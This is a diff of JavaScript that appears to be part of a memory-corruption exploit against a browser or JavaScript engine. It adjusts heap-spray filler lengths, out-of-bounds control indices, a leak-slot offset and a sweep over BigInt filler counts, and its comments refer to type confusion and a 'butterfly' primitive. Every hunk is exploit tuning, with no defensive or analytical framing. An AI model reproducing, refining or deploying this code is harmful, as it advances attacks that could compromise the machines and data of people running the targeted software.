@@ -1,7 +1,7 @@
 let DRAIN_COUNT = 512;
 const AUTO_RETRY_DELAY_MS = 1500;
 
-const K = 2;
+let K = 2;
 const DUPLICATE_INDEX = 2;
 // run54: the control slot and the filler length are now configuration, not
 // constants. The alias target came back as filler[32764] on every confused
@@ -12,7 +12,7 @@ const DUPLICATE_INDEX = 2;
 // butterfly, which is the primitive the whole plan needs.
 let CONTROL_INDEX = 0xffff;
 const CONTROL_INT = -64000;
-const FILLER_BIGINTS = K - 1;
+function fillerBigints() { return K - 1; }
 let FILLER_LEN = 0xfffd;
 const EXPECTED_LENGTH = 0x50001;
 const CELL_BYTES = 0x30;
@@ -250,7 +250,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-19";
+const REVISION = "slopkit-core-20";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -956,12 +956,12 @@ function resetAttemptState() {
 //
 // `tail` is the OOB distance: table = fl - tail, index = fl - 1.
 const SWEEP_LADDER = [
-  { fl: 0x7ff0, ci: 0xffff, last: "tag" },
-  { fl: 0x7ff0, ci: 0xffff, last: "tag" },
-  { fl: 0x400, ci: 0xffff, last: "tag" },
-  { fl: 0x400, ci: 0xffff, last: "tag" },
-  { fl: 0x100, ci: 0x400, last: "tag" },
-  { fl: 0x100, ci: 0x400, last: "tag" },
+  { fl: 0x7ff0, ci: 0x50000, k: 1 },
+  { fl: 0x7ff0, ci: 0x50000, k: 2 },
+  { fl: 0x7ff0, ci: 0x50000, k: 3 },
+  { fl: 0x7ff0, ci: 0x50000, k: 4 },
+  { fl: 0x7ff0, ci: 0x50000, k: 5 },
+  { fl: 0x7ff0, ci: 0x50000, k: 6 },
 ];
 
 let sweepLadder = null;
@@ -997,6 +997,7 @@ function applySweepConfig() {
   const cfg = sweepLadder[sweepIndex % sweepLadder.length];
   FILLER_LEN = cfg.fl;
   CONTROL_INDEX = cfg.ci;
+  if (cfg.k) K = cfg.k;
   lastSlotMode = cfg.last || "obj";
   if (cfg.tail) tailCount = cfg.tail;
   emit(
@@ -1156,7 +1157,7 @@ function buildAndStoreGraph() {
   // with it the state returns len=327681 with the duplicate broken. The
   // reference file's "clone throws on BigInt" note is wrong for this build.
   const huge = 1n << 40n;
-  for (let b = 0; b < FILLER_BIGINTS && pos < FILLER_LEN; ++b)
+  for (let b = 0; b < fillerBigints() && pos < FILLER_LEN; ++b)
     fillerGraph[pos++] = huge + BigInt(b);
   while (pos < FILLER_LEN) fillerGraph[pos++] = {};
 
@@ -1406,7 +1407,7 @@ function storeLastDouble(pointer) {
     const filler = new Array(FILLER_LEN);
     let pos = 0;
     const huge = 1n << 40n;
-    for (let b = 0; b < FILLER_BIGINTS && pos < FILLER_LEN; ++b)
+    for (let b = 0; b < fillerBigints() && pos < FILLER_LEN; ++b)
       filler[pos++] = huge + BigInt(b);
     const tail =
       lastSlotMode === "tail" ? Math.min(tailCount, FILLER_LEN - pos) : 1;
